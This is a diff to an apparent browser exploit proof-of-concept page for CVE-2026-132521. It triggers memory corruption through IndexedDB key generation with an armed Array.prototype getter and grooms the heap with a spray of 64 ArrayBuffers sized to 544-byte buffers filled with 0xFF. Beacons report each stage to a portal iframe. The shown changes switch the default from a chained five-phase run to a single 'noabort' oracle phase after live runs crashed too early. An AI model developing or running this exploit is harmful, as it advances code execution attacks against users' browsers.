@@ -26,9 +26,13 @@
   block (libpas class 34) with a 531-byte ArrayBuffer serialized through
   postMessage() into an exact 544-byte wire buffer filled 0xFF (offsets 13..543).
 
-  Modes (default = noindex -> noabort -> baseline -> twoindex -> spray,
-  chained by IDB events; the first live run 2026-12-27 16:18 died in
-  "baseline" right after pre/post, so the two controls now run FIRST):
+  Modes — one phase per page load.  DEFAULT_MODES (below) is the phase the
+  portal iframe runs (the iframe only appends ?cb=); ?mode=<name> overrides.
+  The earlier chained progression noindex -> noabort -> baseline -> twoindex
+  -> spray crashed ~1-2 ms after the noabort upgrade transaction committed
+  (2026-12-27 19:05/19:20/19:26/19:29 live runs), before any noabort beacon
+  could leave the WebContent, so the default is now the single-phase
+  noabort oracle:
     noindex   — store created with NO index, put of the same sparse-array
                 value, getter armed but never invoked (no index key to
                 generate).  Control: put succeeds, tx complete, gf=0, no
@@ -57,9 +61,10 @@
   Beacon stages: load, pre (before put), post (after put returns), getter
   (inside the getter, BEFORE abort), getter2 (after the spray loop), result
   (req-success/req-error/tx-complete/tx-abort), done, phase-error.
-  Default URL mode can be overridden for manual tests with ?mode=noindex,
-  ?mode=noabort, ?mode=baseline, ?mode=twoindex, or ?mode=spray; the portal
-  iframe only appends ?cb=.
+  The default URL mode is DEFAULT_MODES; ?mode=noindex, ?mode=noabort,
+  ?mode=baseline, ?mode=twoindex, or ?mode=spray overrides it for manual
+  tests.  The portal iframe only appends ?cb=, so changing the default
+  means editing DEFAULT_MODES and letting the next page request pick it up.
 -->
 <title>crash: CVE-2026-132521</title>
 <style>
@@ -103,6 +108,10 @@
   var SPRAY_BYTES = 531;   // + 4-byte version + 1-byte tag + 8-byte length = 544
   var SPRAY_COUNT = 64;
   var ALL_MODES = ["noindex", "noabort", "baseline", "twoindex", "spray"];
+  // Single non-crashing oracle phase for the portal iframe.  The chained
+  // progression died in baseline ~1-2 ms after noabort committed, losing
+  // every noabort beacon; run one phase per page load instead.
+  var DEFAULT_MODES = ["noabort"];
 
   // Parse ?mode=... before installing the Array.prototype getter.  The portal
   // sheet only appends ?cb=<ms>, so the default progression is what the sheet
@@ -120,7 +129,7 @@
   if (ALL_MODES.indexOf(modeParam) >= 0)
     phases = [modeParam];
   else
-    phases = ALL_MODES.slice();
+    phases = DEFAULT_MODES.slice();
 
   var phaseIndex = 0;
   var gen = 0;
@@ -135,7 +144,8 @@
   var sprayCount = 0;
   var phaseFinished = false;
 
-  beacon("load", "page:" + (modeParam || "progression"));
+  beacon("load", "page:" + (modeParam ||
+          (phases.length === 1 ? phases[0] : "progression")));
 
   // One getter for the whole page.  It only acts while `armed` is true; any
   // later hole reads return 1 harmlessly and can never re-enter the trigger.
